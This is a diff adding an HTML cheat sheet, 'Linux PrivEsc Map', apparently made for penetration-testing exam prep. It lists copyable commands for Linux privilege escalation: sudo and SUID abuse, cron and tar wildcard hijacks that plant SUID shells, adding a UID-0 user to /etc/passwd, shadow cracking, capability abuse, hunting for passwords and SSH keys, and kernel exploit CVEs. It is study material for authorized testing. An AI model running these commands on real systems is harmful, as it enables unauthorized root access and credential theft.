@@ -1,0 +1,320 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<meta name="claude:viewport-fit-sides" content="cover">
+<title>Linux PrivEsc Map</title>
+<style>
+  :root{
+    --bg:#0e141b; --panel:#161f2b; --panel-2:#1c2838; --line:#263447;
+    --fg:#e7eef6; --muted:#8aa0b6; --faint:#60748c;
+    --accent:#35d6a6;
+    --g-recon:#35d6a6; --g-vec:#f2b347; --g-last:#f2778f;
+    --warn-bg:#2a2314; --warn-fg:#f2c14e; --warn-bar:#d99a2b;
+    --chip-bg:#1d2a3a; --radius:14px;
+    --mono:"IBM Plex Mono",ui-monospace,SFMono-Regular,Menlo,monospace;
+    --sans:"IBM Plex Sans",system-ui,-apple-system,sans-serif;
+    color-scheme:dark;
+  }
+  @media (prefers-color-scheme:light){
+    :root:not([data-theme="dark"]){
+      --bg:#f4f7fa; --panel:#ffffff; --panel-2:#f0f4f8; --line:#d8e1ea;
+      --fg:#17222e; --muted:#54657a; --faint:#8295a8; --accent:#0f9e78;
+      --g-recon:#0f9e78; --g-vec:#b9791a; --g-last:#c74e68;
+      --warn-bg:#fdf3dc; --warn-fg:#8a5a12; --warn-bar:#e0a53a; --chip-bg:#eef3f8; color-scheme:light;
+    }
+  }
+  :root[data-theme="light"]{
+    --bg:#f4f7fa; --panel:#ffffff; --panel-2:#f0f4f8; --line:#d8e1ea;
+    --fg:#17222e; --muted:#54657a; --faint:#8295a8; --accent:#0f9e78;
+    --g-recon:#0f9e78; --g-vec:#b9791a; --g-last:#c74e68;
+    --warn-bg:#fdf3dc; --warn-fg:#8a5a12; --warn-bar:#e0a53a; --chip-bg:#eef3f8; color-scheme:light;
+  }
+  *{box-sizing:border-box}
+  body{background:var(--bg);color:var(--fg);font-family:var(--sans);line-height:1.5;margin:0}
+  .wrap{max-width:860px;margin:0 auto;padding-left:max(16px,env(safe-area-inset-left,0px));padding-right:max(16px,env(safe-area-inset-right,0px))}
+  header{position:sticky;top:env(safe-area-inset-top,0px);z-index:20;background:var(--bg);border-bottom:1px solid var(--line)}
+  body::before{content:"";position:fixed;inset:0 0 auto;height:env(safe-area-inset-top,0px);z-index:21;background:var(--bg)}
+  .head-inner{max-width:860px;margin:0 auto;padding-left:max(16px,env(safe-area-inset-left,0px));padding-right:max(16px,env(safe-area-inset-right,0px));padding-block:14px}
+  .brand{display:flex;align-items:baseline;gap:10px;flex-wrap:wrap}
+  h1{font-family:var(--mono);font-size:1.25rem;font-weight:600;margin:0;letter-spacing:-.01em}
+  .by{font-size:.72rem;color:var(--faint);font-family:var(--mono)}
+  .tag{color:var(--accent)}
+  .home{font-size:.72rem;color:var(--faint);font-family:var(--mono);text-decoration:none;margin-left:auto}
+  .home:hover{color:var(--accent)}
+  .controls{display:flex;gap:8px;margin-top:12px;flex-wrap:wrap;align-items:center}
+  #q{flex:1;min-width:0;background:var(--panel);border:1px solid var(--line);color:var(--fg);
+     font-family:var(--mono);font-size:.9rem;padding:9px 12px;border-radius:10px}
+  #q::placeholder{color:var(--faint)}
+  #q:focus{outline:2px solid var(--accent);outline-offset:1px}
+  .btn{background:var(--panel);border:1px solid var(--line);color:var(--muted);font-family:var(--mono);
+       font-size:.8rem;padding:9px 12px;border-radius:10px;cursor:pointer;white-space:nowrap}
+  .btn:hover{color:var(--fg);border-color:var(--accent)}
+  main{padding-block:18px 48px}
+  .lead{color:var(--muted);font-size:.86rem;background:var(--panel);border:1px solid var(--line);
+        border-left:3px solid var(--accent);border-radius:12px;padding:11px 14px;margin:4px 0 6px}
+  .lead b{color:var(--fg)}
+  .grouplbl{font-family:var(--mono);font-size:.72rem;letter-spacing:.12em;text-transform:uppercase;
+            color:var(--faint);margin:22px 4px 10px;display:flex;align-items:center;gap:8px}
+  .grouplbl::before{content:"";width:9px;height:9px;border-radius:50%;background:var(--gc)}
+  .phase{background:var(--panel);border:1px solid var(--line);border-left:3px solid var(--gc);
+         border-radius:var(--radius);margin:10px 0;overflow:hidden}
+  .phase.hidden{display:none}
+  .phead{display:flex;align-items:center;gap:12px;padding:14px 16px;cursor:pointer;user-select:none}
+  .num{flex:none;width:30px;height:30px;border-radius:8px;background:var(--panel-2);color:var(--gc);
+       font-family:var(--mono);font-weight:600;font-size:.9rem;display:flex;align-items:center;justify-content:center}
+  .pttl{flex:1;min-width:0}
+  .pttl .nm{font-weight:600;font-size:1rem}
+  .pttl .goal{color:var(--muted);font-size:.84rem;margin-top:1px}
+  .chev{flex:none;color:var(--faint);transition:transform .18s ease;font-family:var(--mono)}
+  .phase.open .chev{transform:rotate(90deg)}
+  .body{border-top:1px solid var(--line);padding:4px 16px 16px;display:none}
+  .phase.open .body{display:block}
+  .seclbl{font-family:var(--mono);font-size:.7rem;letter-spacing:.1em;text-transform:uppercase;
+          color:var(--faint);margin:14px 0 6px}
+  ul.moves{list-style:none;margin:0;padding:0;display:flex;flex-direction:column;gap:5px}
+  ul.moves li{position:relative;padding-left:16px;font-size:.9rem;color:var(--fg)}
+  ul.moves li::before{content:"▸";position:absolute;left:0;color:var(--gc);font-size:.8rem}
+  ul.moves li b{color:var(--gc);font-weight:600}
+  .cmd{position:relative;background:var(--panel-2);border:1px solid var(--line);border-left:3px solid var(--gc);
+       border-radius:8px;margin:6px 0;overflow-x:auto}
+  .cmd code{display:block;font-family:var(--mono);font-size:.82rem;color:var(--fg);padding:9px 46px 9px 12px;white-space:pre}
+  .cmd .cmt{color:var(--faint)}
+  .copy{position:absolute;top:6px;right:6px;background:transparent;border:1px solid var(--line);color:var(--faint);
+        font-family:var(--mono);font-size:.68rem;padding:2px 7px;border-radius:6px;cursor:pointer}
+  .copy:hover{color:var(--fg);border-color:var(--gc)}
+  .copy.ok{color:var(--accent);border-color:var(--accent)}
+  .warn{background:var(--warn-bg);border:1px solid var(--warn-bar);border-left:3px solid var(--warn-bar);
+        border-radius:8px;padding:8px 11px;margin:8px 0;font-size:.82rem;color:var(--warn-fg)}
+  .warn b{font-weight:600}
+  .nores{display:none;text-align:center;color:var(--muted);font-family:var(--mono);padding:40px 0}
+  .nores.show{display:block}
+  footer{border-top:1px solid var(--line);color:var(--faint);font-family:var(--mono);font-size:.74rem;
+         padding-block:18px 10px;line-height:1.8;margin-top:24px}
+  @media (prefers-reduced-motion:reduce){*{transition:none!important}}
+</style>
+</head>
+<body>
+<header>
+  <div class="head-inner">
+    <div class="brand">
+      <h1>Linux <span class="tag">PrivEsc Map</span></h1>
+      <span class="by">// Red</span>
+      <a class="home" href="index.html">← hub</a>
+    </div>
+    <div class="controls">
+      <input id="q" type="text" placeholder="search a vector or command…  (try 'sudo', 'cron', 'suid', 'cap')" autocomplete="off" aria-label="Search">
+      <button class="btn" id="expand">expand all</button>
+      <button class="btn" id="collapse">collapse all</button>
+      <button class="btn" id="theme" title="toggle theme">◐</button>
+    </div>
+  </div>
+</header>
+
+<main class="wrap">
+  <div class="lead"><b>You have a low-priv shell. Goal: UID&nbsp;0.</b> Enumerate first (1–3), work the vectors (4–12) — easy wins before anything fragile — and leave kernel exploits (13) for last.</div>
+
+  <div class="grouplbl" style="--gc:var(--g-recon)">Recon — know the box</div>
+
+  <div class="phase open" style="--gc:var(--g-recon)">
+    <div class="phead"><div class="num">1</div><div class="pttl"><div class="nm">Situational awareness</div><div class="goal">Who am I, what kernel, what can I touch?</div></div><div class="chev">›</div></div>
+    <div class="body">
+      <div class="seclbl">First five commands, every time</div>
+      <div class="cmd"><button class="copy">copy</button><code>id; whoami; hostname
+uname -a               <span class="cmt"># kernel version + arch</span>
+cat /etc/os-release    <span class="cmt"># distro + version</span>
+sudo -l                <span class="cmt"># what can I run as root?</span></code></div>
+      <div class="seclbl">Then map the box</div>
+      <div class="cmd"><button class="copy">copy</button><code>cat /etc/passwd        <span class="cmt"># users with real shells</span>
+ip a; ss -tulpn        <span class="cmt"># interfaces + listening ports</span>
+ls -la /home/*         <span class="cmt"># other users' loot</span></code></div>
+      <ul class="moves"><li><b>sudo -l</b> is the single highest-value check — do it first.</li><li>A service bound only to <b>127.0.0.1</b> is a privesc target you reach locally but not over the network.</li></ul>
+    </div>
+  </div>
+
+  <div class="phase" style="--gc:var(--g-recon)">
+    <div class="phead"><div class="num">2</div><div class="pttl"><div class="nm">Automated enumeration</div><div class="goal">Let a script surface what you'd miss by hand</div></div><div class="chev">›</div></div>
+    <div class="body">
+      <div class="seclbl">LinPEAS — the workhorse</div>
+      <div class="cmd"><button class="copy">copy</button><code><span class="cmt"># on Kali:  python3 -m http.server 80  (from the folder holding linpeas.sh)</span>
+cd /tmp
+wget http://10.250.180.10/linpeas.sh   <span class="cmt"># curl -o on CentOS (no wget)</span>
+chmod +x linpeas.sh
+./linpeas.sh | tee peas.txt</code></div>
+      <div class="seclbl">pspy — watch cron &amp; processes with no root</div>
+      <div class="cmd"><button class="copy">copy</button><code>./pspy64            <span class="cmt"># reveals hidden cron jobs + who runs them</span></code></div>
+      <div class="warn"><b>Read the output.</b> LinPEAS highlights findings <b>red/yellow = almost certainly exploitable</b>. Don't drown in it — triage the 95%+ hits first.</div>
+    </div>
+  </div>
+
+  <div class="phase" style="--gc:var(--g-recon)">
+    <div class="phead"><div class="num">3</div><div class="pttl"><div class="nm">Manual sweep</div><div class="goal">The four finds that catch most vectors</div></div><div class="chev">›</div></div>
+    <div class="body">
+      <div class="cmd"><button class="copy">copy</button><code>find / -perm -4000 -type f 2&gt;/dev/null     <span class="cmt"># SUID binaries</span>
+getcap -r / 2&gt;/dev/null                     <span class="cmt"># capabilities</span>
+find / -writable -type f 2&gt;/dev/null | grep -vE '/proc|/sys'
+cat /etc/crontab; ls -la /etc/cron.*        <span class="cmt"># scheduled jobs</span></code></div>
+      <ul class="moves"><li>Writable file <b>+</b> runs as root (cron/service) <b>=</b> your way in.</li></ul>
+    </div>
+  </div>
+
+  <div class="grouplbl" style="--gc:var(--g-vec)">Escalation Vectors — work these first</div>
+
+  <div class="phase" style="--gc:var(--g-vec)">
+    <div class="phead"><div class="num">4</div><div class="pttl"><div class="nm">sudo rights</div><div class="goal">Abuse what you're allowed to run as root</div></div><div class="chev">›</div></div>
+    <div class="body">
+      <div class="cmd"><button class="copy">copy</button><code>sudo -l                     <span class="cmt"># lists allowed commands</span>
+<span class="cmt"># look each binary up on GTFOBins → "Sudo" section, e.g.:</span>
+sudo find . -exec /bin/sh \; -quit</code></div>
+      <div class="seclbl">Edge cases worth checking</div>
+      <div class="cmd"><button class="copy">copy</button><code><span class="cmt"># env_keep += LD_PRELOAD set? build a .so that runs setuid(0)</span>
+sudo LD_PRELOAD=/tmp/x.so &lt;allowed-binary&gt;
+<span class="cmt"># sudo &lt; 1.8.28:  bypass with -u#-1  (CVE-2019-14287)</span>
+sudo -u#-1 /bin/bash</code></div>
+      <ul class="moves"><li><b>NOPASSWD</b> = no password needed, instant win if the binary is abusable.</li><li><b>(ALL : ALL) ALL</b> with a known user password = just <code>sudo su</code>.</li></ul>
+    </div>
+  </div>
+
+  <div class="phase" style="--gc:var(--g-vec)">
+    <div class="phead"><div class="num">5</div><div class="pttl"><div class="nm">SUID / SGID binaries</div><div class="goal">Run as the file owner (often root)</div></div><div class="chev">›</div></div>
+    <div class="body">
+      <div class="cmd"><button class="copy">copy</button><code>find / -perm -4000 -type f 2&gt;/dev/null
+<span class="cmt"># check each on GTFOBins → "SUID" section</span>
+<span class="cmt"># e.g. a SUID bash keeps root euid:</span>
+/path/to/bash -p</code></div>
+      <ul class="moves"><li>Classic abusable SUID: <b>find, nmap (old --interactive), vim, nano, cp, env, python, less</b>.</li><li>A <b>custom</b> SUID binary? Run <code>strings</code> on it — it may call another command without an absolute path (PATH hijack).</li></ul>
+    </div>
+  </div>
+
+  <div class="phase" style="--gc:var(--g-vec)">
+    <div class="phead"><div class="num">6</div><div class="pttl"><div class="nm">Cron jobs</div><div class="goal">Hijack something root runs on a timer</div></div><div class="chev">›</div></div>
+    <div class="body">
+      <div class="cmd"><button class="copy">copy</button><code>cat /etc/crontab; ls -la /etc/cron.d /etc/cron.daily
+<span class="cmt"># is the script root runs writable by me?</span>
+ls -la /path/to/job.sh
+echo 'cp /bin/bash /tmp/rootbash; chmod +s /tmp/rootbash' &gt;&gt; /path/to/job.sh</code></div>
+      <div class="warn"><b>Wait for the interval</b>, then: <code>/tmp/rootbash -p</code> → root shell. Use <b>pspy</b> to learn the schedule.</div>
+      <ul class="moves"><li>Script called by relative name + writable <b>PATH</b> dir = drop a malicious script of that name earlier in PATH.</li></ul>
+    </div>
+  </div>
+
+  <div class="phase" style="--gc:var(--g-vec)">
+    <div class="phead"><div class="num">7</div><div class="pttl"><div class="nm">Wildcard injection (tar)</div><div class="goal">Turn a <code>*</code> in a root cron into code exec</div></div><div class="chev">›</div></div>
+    <div class="body">
+      <ul class="moves"><li>Root cron runs e.g. <code>tar czf backup.tar.gz *</code> in a dir <b>you can write</b>.</li><li>tar reads filenames <b>as flags</b> — plant <code>--checkpoint</code> options as files.</li></ul>
+      <div class="cmd"><button class="copy">copy</button><code>cd /writable/dir
+echo 'cp /bin/bash /tmp/rb; chmod +s /tmp/rb' &gt; runme.sh
+touch -- '--checkpoint=1'
+touch -- '--checkpoint-action=exec=sh runme.sh'
+<span class="cmt"># next tar run executes runme.sh as root → /tmp/rb -p</span></code></div>
+      <ul class="moves"><li>Same trick works on <b>rsync, 7z, zip</b> wildcards — check GTFOBins for the flag.</li></ul>
+    </div>
+  </div>
+
+  <div class="phase" style="--gc:var(--g-vec)">
+    <div class="phead"><div class="num">8</div><div class="pttl"><div class="nm">Writable /etc/passwd or /etc/shadow</div><div class="goal">Mint a root user, or crack the hashes</div></div><div class="chev">›</div></div>
+    <div class="body">
+      <div class="seclbl">Writable /etc/passwd → add a UID-0 user</div>
+      <div class="cmd"><button class="copy">copy</button><code>openssl passwd -1 -salt red Pass123       <span class="cmt"># make a hash</span>
+echo 'hx:$1$red$HASH:0:0:root:/root:/bin/bash' &gt;&gt; /etc/passwd
+su hx                                      <span class="cmt"># Pass123 → UID 0</span></code></div>
+      <div class="seclbl">Readable /etc/shadow → crack offline</div>
+      <div class="cmd"><button class="copy">copy</button><code>unshadow /etc/passwd /etc/shadow &gt; h.txt
+john --wordlist=/usr/share/wordlists/rockyou.txt h.txt</code></div>
+    </div>
+  </div>
+
+  <div class="phase" style="--gc:var(--g-vec)">
+    <div class="phead"><div class="num">9</div><div class="pttl"><div class="nm">Writable service / systemd unit</div><div class="goal">Own what a root service executes</div></div><div class="chev">›</div></div>
+    <div class="body">
+      <div class="cmd"><button class="copy">copy</button><code>systemctl list-units --type=service
+ls -la /etc/systemd/system/*.service       <span class="cmt"># any writable by me?</span>
+<span class="cmt"># edit ExecStart= to a root payload, then (if allowed):</span>
+systemctl restart &lt;unit&gt;</code></div>
+      <ul class="moves"><li>Also check writable <b>init.d</b> scripts and services whose binary sits in a <b>writable dir</b>.</li></ul>
+    </div>
+  </div>
+
+  <div class="phase" style="--gc:var(--g-vec)">
+    <div class="phead"><div class="num">10</div><div class="pttl"><div class="nm">Linux capabilities</div><div class="goal">A binary with cap_setuid = instant root</div></div><div class="chev">›</div></div>
+    <div class="body">
+      <div class="cmd"><button class="copy">copy</button><code>getcap -r / 2&gt;/dev/null
+<span class="cmt"># python with cap_setuid+ep:</span>
+/usr/bin/python3 -c 'import os; os.setuid(0); os.system("/bin/bash")'</code></div>
+      <ul class="moves"><li>Look for <b>cap_setuid</b>, <b>cap_setgid</b>, <b>cap_dac_override</b> on python, perl, ruby, tar, openssl.</li></ul>
+    </div>
+  </div>
+
+  <div class="phase" style="--gc:var(--g-vec)">
+    <div class="phead"><div class="num">11</div><div class="pttl"><div class="nm">Credential &amp; config leaks</div><div class="goal">Reuse what's lying around</div></div><div class="chev">›</div></div>
+    <div class="body">
+      <div class="cmd"><button class="copy">copy</button><code>grep -rniE 'pass|pwd|secret|api_key' /var/www /etc 2&gt;/dev/null
+cat ~/.bash_history ~/.mysql_history 2&gt;/dev/null
+find / -name id_rsa 2&gt;/dev/null            <span class="cmt"># SSH keys</span></code></div>
+      <ul class="moves"><li>Found a password? <b>Try it everywhere</b> — <code>su root</code>, <code>su otheruser</code>, DB, web panel. Reuse is the norm.</li><li>A readable <b>id_rsa</b> → <code>chmod 600</code> it and <code>ssh -i</code> as that user.</li></ul>
+    </div>
+  </div>
+
+  <div class="phase" style="--gc:var(--g-vec)">
+    <div class="phead"><div class="num">12</div><div class="pttl"><div class="nm">NFS no_root_squash</div><div class="goal">Drop a root SUID shell from your attacker box</div></div><div class="chev">›</div></div>
+    <div class="body">
+      <div class="cmd"><button class="copy">copy</button><code><span class="cmt"># on target — is a share exported no_root_squash?</span>
+cat /etc/exports
+<span class="cmt"># on attacker, AS ROOT:</span>
+showmount -e TARGET
+mount -o rw TARGET:/share /mnt/nfs
+cp /bin/bash /mnt/nfs/rb; chmod +s /mnt/nfs/rb
+<span class="cmt"># back on target:</span>  /share/rb -p</code></div>
+    </div>
+  </div>
+
+  <div class="grouplbl" style="--gc:var(--g-last)">Last Resort</div>
+
+  <div class="phase" style="--gc:var(--g-last)">
+    <div class="phead"><div class="num">13</div><div class="pttl"><div class="nm">Kernel &amp; software exploits</div><div class="goal">When config vectors are exhausted</div></div><div class="chev">›</div></div>
+    <div class="body">
+      <div class="cmd"><button class="copy">copy</button><code>uname -r
+searchsploit linux kernel &lt;version&gt;</code></div>
+      <ul class="moves"><li><b>PwnKit</b> — CVE-2021-4034, pkexec; near-universal on 2021-era boxes.</li><li><b>DirtyPipe</b> — CVE-2022-0847, kernels 5.8–5.16.</li><li><b>DirtyCow</b> — CVE-2016-5195, older kernels.</li></ul>
+      <div class="warn"><b>Genuinely last.</b> Kernel exploits can <b>panic the box</b> and cost you the session. Exhaust 4–12 first, and note it in your report either way.</div>
+    </div>
+  </div>
+
+  <div class="nores" id="nores">no match — try another term</div>
+
+  <footer>
+    enumerate → sudo → SUID → cron → writable files → caps → creds → kernel (last)<br>
+    Built by Red as part of my PNPT prep · Built with AI assistance for formatting<br>
+    Licensed CC BY-NC 4.0 — free to use and share with credit, not for sale.
+  </footer>
+</main>
+
+<script>
+  var phs=[].slice.call(document.querySelectorAll('.phase'));
+  phs.forEach(function(p){p.querySelector('.phead').addEventListener('click',function(){p.classList.toggle('open')})});
+  document.getElementById('expand').addEventListener('click',function(){phs.forEach(function(p){if(!p.classList.contains('hidden'))p.classList.add('open')})});
+  document.getElementById('collapse').addEventListener('click',function(){phs.forEach(function(p){p.classList.remove('open')})});
+  var q=document.getElementById('q'),nores=document.getElementById('nores');
+  q.addEventListener('input',function(){
+    var t=q.value.trim().toLowerCase(),any=false;
+    phs.forEach(function(p){
+      var hit=!t||p.textContent.toLowerCase().indexOf(t)>-1;
+      p.classList.toggle('hidden',!hit); if(hit){any=true; if(t)p.classList.add('open');}
+    });
+    nores.classList.toggle('show',!any);
+  });
+  [].slice.call(document.querySelectorAll('.copy')).forEach(function(b){
+    b.addEventListener('click',function(e){
+      e.stopPropagation();
+      var code=b.parentElement.querySelector('code').innerText;
+      navigator.clipboard.writeText(code).then(function(){b.textContent='copied';b.classList.add('ok');setTimeout(function(){b.textContent='copy';b.classList.remove('ok')},1200)});
+    });
+  });
+  document.getElementById('theme').addEventListener('click',function(){
+    var cur=document.documentElement.getAttribute('data-theme');
+    document.documentElement.setAttribute('data-theme',cur==='light'?'dark':'light');
+  });
+</script>
+</body>
+</html>
